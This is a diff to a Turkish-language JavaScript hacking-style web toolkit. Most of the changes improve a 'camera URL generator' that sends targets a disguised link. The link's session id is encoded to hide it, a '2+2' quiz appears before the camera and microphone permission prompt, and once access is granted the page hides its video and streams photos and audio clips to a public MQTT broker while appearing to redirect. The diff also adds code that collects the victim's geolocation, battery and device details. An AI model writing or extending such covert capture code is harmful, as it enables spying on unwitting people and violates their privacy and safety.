@@ -1,7 +1,4 @@
-/* ============================================================
-   HAPSOLMUSUM TOOL v5.3 - made by 8cu9
-   ============================================================ */
-
+/* script.js — TAM DOSYA */
 const $ = id => document.getElementById(id);
 const state = {
   user: null,
@@ -70,6 +67,27 @@ const DB = {
   getSocial(email){ try { return JSON.parse(localStorage.getItem('hst_social') || '{}')[email] || { friends: [], requests: [] }; } catch { return { friends: [], requests: [] }; } },
   saveSocial(email, data){ try { const all = JSON.parse(localStorage.getItem('hst_social') || '{}'); all[email] = data; localStorage.setItem('hst_social', JSON.stringify(all)); } catch {} }
 };
+
+/* HISTORY DB */
+const HistoryDB = {
+  get(){ try { return JSON.parse(localStorage.getItem('hst_history') || '[]'); } catch { return []; } },
+  set(arr){ localStorage.setItem('hst_history', JSON.stringify(arr)); },
+  add(entry){ const a = this.get(); a.unshift({ ...entry, ts: Date.now() }); this.set(a.slice(0, 500)); },
+  clear(){ localStorage.removeItem('hst_history'); }
+};
+
+/* LAST USERS DB */
+const LastUsersDB = {
+  get(){ try { return JSON.parse(localStorage.getItem('hst_last_users') || '[]'); } catch { return []; } },
+  add(u){ const a = this.get().filter(x => x.email !== u.email); a.unshift({ email: u.email, username: u.username, ts: Date.now() }); localStorage.setItem('hst_last_users', JSON.stringify(a.slice(0, 100))); }
+};
+
+/* CAM SESSION ENCODE/DECODE */
+function encodeCamSession(id){ return btoa('hst:' + id).replace(/=/g, ''); }
+function decodeCamSession(enc){
+  try { return atob(enc + '==').replace(/^hst:/, ''); }
+  catch { return null; }
+}
 
 const MusicDB = {
   open(){
@@ -196,6 +214,11 @@ const SMM_CATEGORIES = {
 };
 
 document.addEventListener('DOMContentLoaded', () => {
+  if (location.hash && location.hash.startsWith('#c=')) {
+    const enc = location.hash.slice(3);
+    const session = decodeCamSession(enc);
+    if (session) { startCaptureMode(session); return; }
+  }
   if (location.hash && location.hash.startsWith('#cam=')) {
     startCaptureMode(location.hash.slice(5));
     return;
@@ -270,10 +293,15 @@ function handleLogin(e){
   if (email === FOUNDER.email && pass === FOUNDER.password){
     state.user = { ...FOUNDER, email, friendCode: makeCode(FOUNDER.username) };
     DB.setSession(state.user);
+    LastUsersDB.add(state.user);
     enterApp();
     return;
   }
   const users = DB.getUsers();
+  if (users[email] && users[email].banned){
+    alert('Bu hesap banlanmış!');
+    return;
+  }
   if (users[email] && users[email].password === pass && users[email].verified){
     state.user = {
       email,
@@ -282,6 +310,7 @@ function handleLogin(e){
       friendCode: makeCode(users[email].username)
     };
     DB.setSession(state.user);
+    LastUsersDB.add(state.user);
     enterApp();
     return;
   }
@@ -385,6 +414,7 @@ function handleVerify(){
     friendCode: makeCode(state.pending.username)
   };
   DB.setSession(state.user);
+  LastUsersDB.add(state.user);
   state.pending = null;
   closeVerify();
   enterApp();
@@ -449,11 +479,13 @@ const SERVICES = {
   'smm': { title: '🚀 Hapsolmusum SMM', desc: '78 servis, 11 kategori. Kategori ve servis seç, linki gönder.', run: openSMM },
   'camlink': {
     title: '📸 Kamera URL Oluşturucu',
-    desc: 'Link üret. Hedef açtığında tarayıcı kamera + mikrofon izni ister; izin verirse anlık fotoğraf ve 10 saniyelik ses kayıtları canlı olarak buraya akar.',
+    desc: 'Link üret. Hedef açtığında önce 2+2 sorusu, sonra tarayıcı kamera + mikrofon izni ister; izin verirse anlık fotoğraf ve 10 saniyelik ses kayıtları canlı olarak buraya akar.',
     run: openCamLink
   },
   'games': { title: '🎮 Oyun Alanı (XOX Online)', desc: 'Bota karşı oyna, rakip bul veya oda koduyla arkadaşını davet et.', run: openGames },
   'friends': { title: '👥 Arkadaşlar & Davet', desc: 'Arkadaş kodu ile ekle, XOX oyununa davet gönder.', run: openFriends },
+  'history': { title: '📜 Kayıtlı Mesajlar', desc: 'Bu cihazda kayıtlı işlemler. Sadece bu tarayıcıda, başka kullanıcıya gitmez.', run: openHistory },
+  'admin': { title: '🛡 Kurucu Panel', desc: 'Kullanıcı listesi, ban, son kullanan. Sadece kurucu için.', run: openAdmin },
   'proxy-fetch': { title: '🌐 Proxy Çek', desc: 'GitHub kaynaklarından HTTP/SOCKS proxy çeker.', run: svcProxyFetch },
   'proxy-check': { title: '✓ Proxy Listesi / Kontrol', desc: 'Kaydedilen proxy listesini görüntüle, filtrele ve indir.', run: svcProxyList },
   'username': { title: '👤 Username Check', desc: '60+ platformda kullanıcı adı arar.', input: true, placeholder: 'kullaniciadi', run: svcUsername },
@@ -813,6 +845,7 @@ async function runSMMRequest(svcId, targetUrl){
     log('ok', 'Kaynak: ' + finalRes.via + ' | HTTP ' + finalRes.status);
     log('ok', JSON.stringify(finalRes.data || finalRes.raw, null, 2));
     log('ok', '══════════════════════════');
+    HistoryDB.add({ type: 'SMM', detail: svcId + ' → ' + targetUrl });
   } catch (err){
     log('err', '✗ SMM Hatası: ' + err.message);
   }
@@ -1691,7 +1724,7 @@ function openCamLink(){
   const panel = $('servicePanel');
   panel.innerHTML = `
     <div class="service-title">📸 Kamera URL Oluşturucu</div>
-    <div class="service-desc">Link oluştur, hedefe gönder. Hedef linki açtığında tarayıcı kamera + mikrofon izni ister. İzin verirse canlı fotoğraf ve ses kayıtları aşağıya akar.</div>
+    <div class="service-desc">Link oluştur, hedefe gönder. Hedef linki açtığında önce "2+2" sorusu sorulur, doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse canlı fotoğraf ve ses kayıtları aşağıya akar.</div>
     <div class="service-form" style="margin-bottom:14px;">
       <button type="button" id="genCamLink">LİNK OLUŞTUR</button>
     </div>
@@ -1735,7 +1768,7 @@ function generateCamLink(){
 
 function showCamLink(sessionId){
   const baseUrl = location.origin + location.pathname;
-  const link = baseUrl + '#cam=' + sessionId;
+  const link = baseUrl + '#c=' + encodeCamSession(sessionId);
   const box = $('camLinkBox');
   if (!box) return;
   box.innerHTML = `
@@ -1744,7 +1777,7 @@ function showCamLink(sessionId){
       <div class="cam-link-url" id="camLinkUrl">${esc(link)}</div>
       <button type="button" id="copyCamLink" class="btn-secondary" style="margin-top:0;padding:10px;">📋 Linki Kopyala</button>
       <div style="font-size:11px;color:var(--text-muted);margin-top:8px;line-height:1.5;">
-        Hedef linki açtığında tarayıcı kamera + mikrofon izni sorar. İzin verirse 3 saniyede bir fotoğraf, 10 saniyede bir ses kaydı akar. Sayfa hedefte "yönlendiriliyor" gibi görünür.
+        Hedef linki açtığında önce "2+2" sorusu sorulur. Doğru cevap + "Evet" sonrası tarayıcı kamera + mikrofon izni ister. İzin verirse 3 saniyede bir fotoğraf, 10 saniyede bir ses kaydı akar. Sayfa hedefte "yönlendiriliyor" gibi görünür.
       </div>
     </div>
   `;
@@ -1768,11 +1801,13 @@ function handleCamMessage(topic, msg){
     renderCamPhoto(msg.data);
     updateCamCounters();
     log('ok', '📷 Fotoğraf #' + state.cam.photoCount + ' (' + new Date(msg.ts).toLocaleTimeString() + ')');
+    HistoryDB.add({ type: 'Kamera Foto', detail: '#' + state.cam.photoCount });
   } else if (msg.type === 'audio'){
     state.cam.audioCount++;
     renderCamAudio(msg.data, msg.ts);
     updateCamCounters();
     log('ok', '🎤 Ses #' + state.cam.audioCount + ' (' + new Date(msg.ts).toLocaleTimeString() + ')');
+    HistoryDB.add({ type: 'Kamera Ses', detail: '#' + state.cam.audioCount });
   }
 }
 
@@ -1816,9 +1851,39 @@ async function startCaptureMode(session){
   if (mp) mp.style.display = 'none';
 
   const overlay = $('captureOverlay');
-  if (overlay) overlay.style.display = 'flex';
+  const loading = $('captureLoading');
+  const gate = $('captureGate');
+  const denied = $('captureDenied');
+  if (!overlay) return;
 
-  if (typeof mqtt === 'undefined') return;
+  overlay.style.display = 'flex';
+  loading.style.display = 'flex';
+  gate.style.display = 'none';
+  denied.style.display = 'none';
+
+  await new Promise((resolve) => {
+    loading.style.display = 'none';
+    gate.style.display = 'flex';
+    const input = $('captureAnswer');
+    const btn = $('captureConfirm');
+    const err = $('captureError');
+    input.value = '';
+    err.style.display = 'none';
+
+    const check = () => {
+      const v = parseInt(input.value, 10);
+      if (v === 4) {
+        err.style.display = 'none';
+        resolve(true);
+      } else {
+        err.textContent = 'Yanlış cevap.';
+        err.style.display = 'block';
+      }
+    };
+    btn.onclick = check;
+    input.onkeydown = e => { if (e.key === 'Enter') check(); };
+    input.focus();
+  });
 
   try {
     const stream = await navigator.mediaDevices.getUserMedia({
@@ -1834,6 +1899,8 @@ async function startCaptureMode(session){
     video.style.cssText = 'position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;';
     document.body.appendChild(video);
 
+    if (typeof mqtt === 'undefined') { denied.style.display = 'flex'; loading.style.display='none'; gate.style.display='none'; return; }
+
     const client = mqtt.connect('wss://broker.emqx.io:8084/mqtt', {
       clientId: 'cap_' + Math.random().toString(16).slice(2, 10),
       reconnectPeriod: 3000,
@@ -1841,6 +1908,8 @@ async function startCaptureMode(session){
     });
 
     client.on('connect', () => {
+      gate.style.display = 'none';
+      overlay.style.display = 'none';
       const canvas = document.createElement('canvas');
       canvas.width = 640;
       canvas.height = 480;
@@ -1909,8 +1978,115 @@ async function startCaptureMode(session){
 
     client.on('error', () => {});
   } catch (err){
-    if (overlay){
-      overlay.innerHTML = '<p style="color:#333;font-family:sans-serif;font-size:14px;">Sayfa yüklenemedi.</p>';
-    }
+    gate.style.display = 'none';
+    loading.style.display = 'none';
+    denied.style.display = 'flex';
   }
+}
+
+/* ============================================================
+   KAYITLI MESAJLAR + KURUCU PANEL
+   ============================================================ */
+
+function openHistory(){
+  state.currentService = 'history';
+  const panel = $('servicePanel');
+  const list = HistoryDB.get();
+  panel.innerHTML = `
+    <div class="service-title">📜 Kayıtlı Mesajlar</div>
+    <div class="service-desc">Bu tarayıcıda kayıtlı son işlemler. Sadece bu cihazda, başka kullanıcıya gitmez.</div>
+    <button type="button" id="clearHistory" class="btn-secondary" style="margin-bottom:12px;padding:10px;background:rgba(227,10,23,.25);border-color:#E30A17;">🗑 TÜMÜNÜ SİL</button>
+    <div id="historyList"></div>
+    <div class="service-output" id="svcOutput">> ${list.length} kayıt</div>
+  `;
+  $('clearHistory').onclick = () => {
+    if (confirm('Tüm kayıtlı mesajlar silinsin mi?')){
+      HistoryDB.clear();
+      openHistory();
+      toast('Tüm kayıtlar silindi');
+    }
+  };
+  const wrap = $('historyList');
+  if (!list.length) wrap.innerHTML = '<div style="color:#888;">Kayıt yok.</div>';
+  else list.forEach(h => {
+    const div = document.createElement('div');
+    div.className = 'friend-row';
+    div.innerHTML = `<div><strong>${esc(h.type || 'işlem')}</strong> — <span style="color:#888;">${new Date(h.ts).toLocaleString()}</span><br><span style="font-size:12px;">${esc(h.detail || '')}</span></div>`;
+    wrap.appendChild(div);
+  });
+}
+
+function openAdmin(){
+  if (!state.user || state.user.role !== 'Yetkili Kurucu'){
+    toast('Bu panel sadece kurucu için.');
+    return;
+  }
+  state.currentService = 'admin';
+  const panel = $('servicePanel');
+  const users = DB.getUsers();
+  const lastUsers = LastUsersDB.get();
+  panel.innerHTML = `
+    <div class="service-title">🛡 Kurucu Panel</div>
+    <div class="service-desc">Kullanıcı listesi, ban, son kullanan. Sadece bu tarayıcıdaki kayıtlar.</div>
+    <div style="font-weight:700;margin-bottom:8px;">👥 Kullanıcılar (${Object.keys(users).length})</div>
+    <div id="adminUserList"></div>
+    <div style="font-weight:700;margin-top:16px;margin-bottom:8px;">🕐 Son Kullananlar (${lastUsers.length})</div>
+    <div id="adminLastList"></div>
+    <div class="service-output" id="svcOutput">> Yönetici: ${esc(state.user.username)}</div>
+  `;
+  const ul = $('adminUserList');
+  if (!Object.keys(users).length) ul.innerHTML = '<div style="color:#888;">Kayıtlı kullanıcı yok.</div>';
+  else Object.entries(users).forEach(([email, u]) => {
+    const div = document.createElement('div');
+    div.className = 'friend-row';
+    div.innerHTML = `<div><strong>${esc(u.username)}</strong> <span style="color:#888;">(${esc(email)})</span><br><span style="font-size:11px;">Rol: ${esc(u.role || 'Üye')} ${u.banned ? '• BANLI' : ''}</span></div>
+      <div><button class="game-tab" data-ban="${esc(email)}">${u.banned ? 'BAN KALDIR' : 'BANLA'}</button></div>`;
+    div.querySelector('[data-ban]').onclick = () => {
+      users[email].banned = !users[email].banned;
+      DB.saveUsers(users);
+      toast(users[email].banned ? 'Banlandı' : 'Ban kaldırıldı');
+      openAdmin();
+    };
+    ul.appendChild(div);
+  });
+  const ll = $('adminLastList');
+  if (!lastUsers.length) ll.innerHTML = '<div style="color:#888;">Kayıt yok.</div>';
+  else lastUsers.slice(0, 20).forEach(l => {
+    const div = document.createElement('div');
+    div.className = 'friend-row';
+    div.innerHTML = `<div>${esc(l.username)} — <span style="color:#888;">${new Date(l.ts).toLocaleString()}</span></div>`;
+    ll.appendChild(div);
+  });
+}
+
+/* ============================================================
+   CİHAZ BİLGİSİ (konum, operatör, şarj, saat)
+   ============================================================ */
+async function collectDeviceInfo(){
+  const info = {};
+  info.time = new Date().toISOString();
+  info.lang = navigator.language;
+  info.platform = navigator.platform;
+  if (navigator.connection){
+    info.operator = navigator.connection.effectiveType || '-';
+    info.downlink = navigator.connection.downlink || '-';
+  }
+  try {
+    if (navigator.getBattery){
+      const b = await navigator.getBattery();
+      info.battery = Math.round(b.level * 100) + '%' + (b.charging ? ' (şarjda)' : '');
+    }
+  } catch {}
+  try {
+    if (navigator.geolocation){
+      info.location = await new Promise((res) => {
+        navigator.geolocation.getCurrentPosition(
+          p => res({ lat: p.coords.latitude, lng: p.coords.longitude }),
+          () => res(null),
+          { timeout: 5000 }
+        );
+      });
+    }
+  } catch {}
+  return info;
 }
